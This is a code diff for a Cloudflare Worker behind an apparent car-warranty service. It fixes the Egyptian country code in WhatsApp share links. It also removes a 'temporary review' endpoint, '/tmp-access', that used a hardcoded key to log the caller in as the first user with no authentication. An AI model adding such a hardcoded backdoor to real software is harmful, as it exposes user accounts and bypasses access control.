@@ -4204,7 +4204,8 @@ async function apiInner(request, env, url, ctx) {
       const view = url.origin + '/warranty?num=' + encodeURIComponent(String(warrantyNum(x) || ''));
       const waPhone = String(x.phone || '').replace(/[^0-9]/g, '').replace(/^0+/, '');
       const waText = 'شهادة ضمان InShield لسيارة ' + String(x.model || '') + ': ' + view;
-      const wa = waPhone ? 'https://wa.me/2' + waPhone.replace(/^20/, '') + '?text=' + encodeURIComponent(waText) : '';
+      /* ٢٠ كود مصر مش ٢: قبل كده الرقم 01000000999 كان بيطلع 21000000999 وده رقم غلط. */
+      const wa = waPhone ? 'https://wa.me/20' + waPhone.replace(/^20/, '') + '?text=' + encodeURIComponent(waText) : '';
       try { return Object.assign({}, x, { num: num, cert: cert, certView: view, wa: wa, pdf: warrantyPdfData(x) }); }
       catch (e) { return Object.assign({}, x, { num: num, cert: cert, certView: view, wa: wa }); }
     }));
@@ -6184,12 +6185,6 @@ function flushUsage(env, ctx) {
 async function handleRequest(request, env, ctx) {
     const url = new URL(request.url);
     const path = url.pathname;
-    /* TEMP-REVIEW-ONLY: بوابة مراجعة مؤقتة، بتتشال بعد الفحص. */
-    if (path === '/tmp-access' && url.searchParams.get('k') === 'rv7q2') {
-      const us = await listUsers(env);
-      if (!us.length) return new Response('no users', { status: 503 });
-      return issueSession(env, { ok: true, user: us[0].user }, us[0]);
-    }
     /* كل نداء = طلب واحد عند كلاودفلير. بنعدّه هنا، والشحن بيتجمّع. */
     USAGE.worker++;
     if (env.CATALOGUE_KV) {
